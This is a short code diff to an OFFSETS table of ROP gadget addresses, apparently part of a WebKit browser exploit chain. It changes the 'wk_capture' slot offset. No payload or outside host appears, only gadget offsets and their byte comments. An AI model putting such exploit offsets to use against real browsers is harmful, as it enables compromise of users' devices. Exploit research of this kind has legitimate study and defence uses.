@@ -18,7 +18,7 @@ const OFFSETS = {
 
   // ── ROP slots (measured) ──
   wk_ret: 0x2bc4,                    // c3
-  wk_capture: 0x2bc4,                // ret doubles as a capture slot
+  wk_capture: 0x2acc45b,                // ret doubles as a capture slot
   wk_pop_rax_ret: 0x2bc3,            // 58 c3
   wk_pop_rdi_ret: 0x2bbf,
   wk_pop_rsi_ret: 0x2bc0,
